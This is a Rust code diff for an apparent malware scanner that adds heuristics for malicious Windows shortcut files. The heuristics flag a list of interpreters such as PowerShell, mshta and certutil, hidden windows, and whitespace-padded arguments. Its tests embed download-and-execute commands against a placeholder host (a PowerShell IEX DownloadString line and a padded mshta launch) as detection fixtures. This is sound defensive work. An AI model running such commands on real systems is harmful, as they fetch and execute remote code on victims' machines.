@@ -153,6 +153,97 @@ pub fn heuristic_match(data: &[u8], rules: &ScriptRules, location: &str) -> Opti
     })
 }
 
+/// Программы, которые выполняют переданную им команду или скрипт.
+const INTERPRETERS: &[&str] = &[
+    "powershell.exe",
+    "pwsh.exe",
+    "cmd.exe",
+    "mshta.exe",
+    "wscript.exe",
+    "cscript.exe",
+    "rundll32.exe",
+    "regsvr32.exe",
+    "msiexec.exe",
+    "conhost.exe",
+    "forfiles.exe",
+    "certutil.exe",
+    "bitsadmin.exe",
+];
+
+/// Ярлык (`.lnk`): признаки скриптов в команде, которую он выполнит, плюс
+/// признаки самого ярлыка — запуск интерпретатора и аргументы, сдвинутые
+/// пробелами за край поля «Объект» в свойствах. Так рассылают ярлыки в
+/// архивах вместо документов.
+pub fn shortcut_match(data: &[u8], rules: &ScriptRules, location: &str) -> Option<RuleMatch> {
+    let link = smoky_core::lnk::parse(data)?;
+    let base = link
+        .target
+        .rsplit(['\\', '/'])
+        .next()
+        .unwrap_or_default()
+        .to_ascii_lowercase();
+    let interpreter = INTERPRETERS.contains(&base.as_str()) && !link.arguments.trim().is_empty();
+    let text = format!("{} {}", link.command_line(), link.relative_path);
+    let mut found = indicators(text.as_bytes(), rules);
+    if found.is_empty() && !interpreter {
+        return None;
+    }
+    if interpreter {
+        found.push((
+            "lnk_interpreter".into(),
+            "Shortcut launches a command interpreter with arguments".into(),
+            "T1204.002".into(),
+            25,
+        ));
+        if link.hidden_window() {
+            found.push((
+                "lnk_hidden".into(),
+                "Interpreter window is minimized and not activated".into(),
+                "T1564.003".into(),
+                20,
+            ));
+        }
+    }
+    let padded = link
+        .arguments
+        .as_bytes()
+        .windows(128)
+        .any(|w| w.iter().all(|b| b.is_ascii_whitespace()));
+    if padded {
+        found.push((
+            "lnk_padding".into(),
+            "Arguments are padded with whitespace to hide the command".into(),
+            "T1036".into(),
+            30,
+        ));
+    }
+    let score = score(&found, rules);
+    if score < rules.report_score {
+        return None;
+    }
+    let mitre: BTreeSet<&str> = found.iter().map(|f| f.2.as_str()).collect();
+    Some(RuleMatch {
+        rule: "SMOKY_Shortcut_Heuristics".into(),
+        namespace: "smoky-heuristics".into(),
+        description: format!(
+            "{}. Runs: {}",
+            found
+                .iter()
+                .map(|f| f.1.as_str())
+                .collect::<Vec<_>>()
+                .join("; "),
+            smoky_core::redact::command_line(&text.chars().take(512).collect::<String>())
+        ),
+        author: "smoky".into(),
+        score: i64::from(score),
+        reference: format!(
+            "MITRE ATT&CK {}",
+            mitre.into_iter().collect::<Vec<_>>().join(", ")
+        ),
+        location: location.to_string(),
+    })
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -226,5 +317,72 @@ mod tests {
         assert!(is_script("dir/x.vbs", &rules()));
         assert!(!is_script("x.exe", &rules()));
         assert!(!is_script("ps1", &rules()));
+    }
+
+    fn lnk(target: &str, args: &str, show: u32) -> Vec<u8> {
+        let utf16 =
+            |s: &str| -> Vec<u8> { s.encode_utf16().flat_map(|u| u.to_le_bytes()).collect() };
+        let mut d = vec![0u8; 0x4C];
+        d[0] = 0x4C;
+        d[4..20].copy_from_slice(&[
+            0x01, 0x14, 0x02, 0x00, 0x00, 0x00, 0x00, 0x00, 0xC0, 0x00, 0x00, 0x00, 0x00, 0x00,
+            0x00, 0x46,
+        ]);
+        // HasRelativePath | HasArguments | IsUnicode
+        d[0x14..0x18].copy_from_slice(&(0x08u32 | 0x20 | 0x80).to_le_bytes());
+        d[0x3C..0x40].copy_from_slice(&show.to_le_bytes());
+        for s in [target, args] {
+            d.extend((s.encode_utf16().count() as u16).to_le_bytes());
+            d.extend(utf16(s));
+        }
+        d.extend(0u32.to_le_bytes());
+        d
+    }
+
+    #[test]
+    fn malicious_shortcuts() {
+        let r = rules();
+        let m = shortcut_match(
+            &lnk(
+                r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+                "-w hidden -c IEX (New-Object Net.WebClient).DownloadString('http://x.test/a')",
+                7,
+            ),
+            &r,
+            "",
+        )
+        .unwrap();
+        assert_eq!(m.rule, "SMOKY_Shortcut_Heuristics");
+        assert!(m.score >= 50 && m.score < 80, "{}", m.score);
+
+        let padded = format!("{}/c start mshta http://x.test/a", " ".repeat(200));
+        let m = shortcut_match(
+            &lnk(r"C:\Windows\System32\cmd.exe", &padded, 7),
+            &r,
+            "a.zip",
+        )
+        .unwrap();
+        assert!(m.description.contains("padded"));
+        assert_eq!(m.location, "a.zip");
+    }
+
+    #[test]
+    fn ordinary_shortcuts() {
+        let r = rules();
+        assert!(shortcut_match(
+            &lnk(r"C:\Program Files\App\app.exe", "--profile 1", 1),
+            &r,
+            ""
+        )
+        .is_none());
+        assert!(shortcut_match(&lnk(r"C:\Windows\System32\cmd.exe", "", 1), &r, "").is_none());
+        // Интерпретатор с безобидной командой — ниже порога
+        assert!(shortcut_match(
+            &lnk(r"C:\Windows\System32\cmd.exe", "/k cd C:\\src", 1),
+            &r,
+            ""
+        )
+        .is_none());
+        assert!(shortcut_match(b"not a shortcut", &r, "").is_none());
     }
 }
